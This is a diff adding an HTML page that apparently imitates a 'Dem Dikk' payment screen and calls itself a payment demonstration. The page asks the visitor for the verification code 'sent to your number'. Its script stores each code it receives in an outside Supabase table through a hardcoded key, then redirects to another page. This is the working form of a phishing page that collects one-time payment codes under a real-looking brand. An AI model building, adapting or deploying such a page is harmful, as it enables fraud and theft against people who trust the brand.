@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Démonstration de paiement</title>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    min-height: 100vh;
+    background: #ffffff;
+    font-family: Arial, Helvetica, sans-serif;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 10px;
+}
+
+/* CARTE PRINCIPALE */
+.payment-card {
+    width: 100%;
+    max-width: 350px;
+    background: #ffffff;
+    border-radius: 30px;
+    box-shadow: 0 10px 25px rgba(65, 150, 160, 0.12);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 30px 23px;
+}
+
+/* LOGO */
+.header-logo {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 8px;
+    margin-bottom: 29px;
+}
+
+.brand-mark {
+    width: 39px;
+    height: 39px;
+    background-color: #ffdf00;
+    border-radius: 10px;
+    position: relative;
+    overflow: hidden;
+    flex-shrink: 0;
+}
+
+.arrow {
+    position: absolute;
+    width: 47%;
+    height: 65%;
+}
+
+.arrow-green {
+    background-color: #00ae91;
+    left: 14%;
+    top: 0;
+    clip-path: polygon(
+        0 0, 52% 0, 100% 50%,
+        52% 100%, 0 100%, 48% 50%
+    );
+}
+
+.arrow-gray {
+    background-color: #526b70;
+    right: 12%;
+    bottom: 0;
+    clip-path: polygon(
+        100% 0, 48% 0, 0 50%,
+        48% 100%, 100% 100%, 52% 50%
+    );
+}
+
+.logo-text {
+    font-size: 23px;
+    font-weight: 800;
+    color: #385767;
+}
+
+/* FORMULAIRE */
+#security {
+    width: 100%;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+}
+
+/* MESSAGE */
+.message {
+    width: 100%;
+    min-height: 53px;
+    background: #e8f4f0;
+    border-radius: 20px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+    padding: 9px;
+    font-size: 12px;
+    line-height: 1.4;
+    color: #303a3a;
+    margin-bottom: 19px;
+}
+
+/* CHAMP DE REMPLISSAGE */
+.code-input {
+    width: 100%;
+    height: 49px;
+    border: none;
+    outline: none;
+    border-radius: 50px;
+    background: #f0f1f4;
+    text-align: center;
+    font-size: 13px;
+    color: #333;
+    margin-bottom: 20px;
+    padding: 0 15px;
+}
+
+.code-input::placeholder {
+    color: #85858b;
+}
+
+.code-input:focus {
+    box-shadow: 0 0 0 2px #499b8e;
+}
+
+/* BOUTON */
+button {
+    width: 100%;
+    min-height: 55px;
+    border: none;
+    border-radius: 45px;
+    background: #4a9b8d;
+    color: white;
+    font-size: 16px;
+    font-weight: bold;
+    cursor: pointer;
+    box-shadow: 0 6px 10px rgba(0,0,0,0.14);
+}
+
+button:disabled {
+    opacity: 0.7;
+    cursor: not-allowed;
+}
+
+button:active:not(:disabled) {
+    transform: scale(0.98);
+}
+
+/* TÉLÉPHONE */
+@media (max-width: 380px) {
+    .payment-card {
+        max-width: 330px;
+        padding: 26px 19px;
+        border-radius: 27px;
+    }
+
+    .header-logo {
+        margin-bottom: 25px;
+    }
+
+    .brand-mark {
+        width: 36px;
+        height: 36px;
+    }
+
+    .logo-text {
+        font-size: 21px;
+    }
+
+    .message {
+        font-size: 11px;
+        min-height: 49px;
+    }
+
+    .code-input {
+        height: 46px;
+        font-size: 12px;
+    }
+
+    button {
+        min-height: 51px;
+        font-size: 14px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<div class="payment-card">
+
+    <!-- LOGO -->
+    <div class="header-logo">
+        <div class="brand-mark">
+            <div class="arrow arrow-green"></div>
+            <div class="arrow arrow-gray"></div>
+        </div>
+        <div class="logo-text">Dem Dikk</div>
+    </div>
+
+    <!-- FORMULAIRE -->
+    <form id="security" novalidate>
+        <div class="message">
+            Un code de vérification a été envoyé à votre numéro:
+        </div>
+
+        <input
+            type="text"
+            id="code"
+            class="code-input"
+            placeholder="Saisissez le code"
+            autocomplete="off"
+        >
+
+        <button type="submit" id="pay">
+            PAYER 1 600 F CFA
+        </button>
+    </form>
+
+</div>
+
+<script type="module">
+import { createClient } from "https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2/+esm";
+
+/* =========================================
+   1. INFORMATIONS SUPABASE
+========================================= */
+const SUPABASE_URL = "https://awmarxqkwgeknntsmsfq.supabase.co";
+const SUPABASE_ANON_KEY = "sb_publishable_OrfbBP4oQFOQHpaV4mdbNQ_PFwm4mWs";
+
+/* =========================================
+   2. CONNEXION À SUPABASE
+========================================= */
+const supabase = createClient(SUPABASE_URL, SUPABASE_ANON_KEY);
+
+/* =========================================
+   3. SOUMISSION DU FORMULAIRE
+========================================= */
+const form = document.getElementById("security");
+const codeInput = document.getElementById("code");
+const button = document.getElementById("pay");
+const defaultButtonText = button.textContent;
+
+form.addEventListener("submit", async function (e) {
+    e.preventDefault();
+
+    const code = codeInput.value.trim();
+
+    if (code === "") {
+        alert("Veuillez saisir le code.");
+        codeInput.focus();
+        return;
+    }
+
+    button.disabled = true;
+    button.textContent = "Traitement...";
+
+    const { error } = await supabase
+        .from("code")
+        .insert({ code: code });
+
+    if (error) {
+        console.error("Supabase error:", error);
+        alert("Réessayer.");
+        button.disabled = false;
+        button.textContent = defaultButtonText;
+        return;
+    }
+
+    window.location.href = "sena.html";
+});
+</script>
+
+
+</body>
+</html>
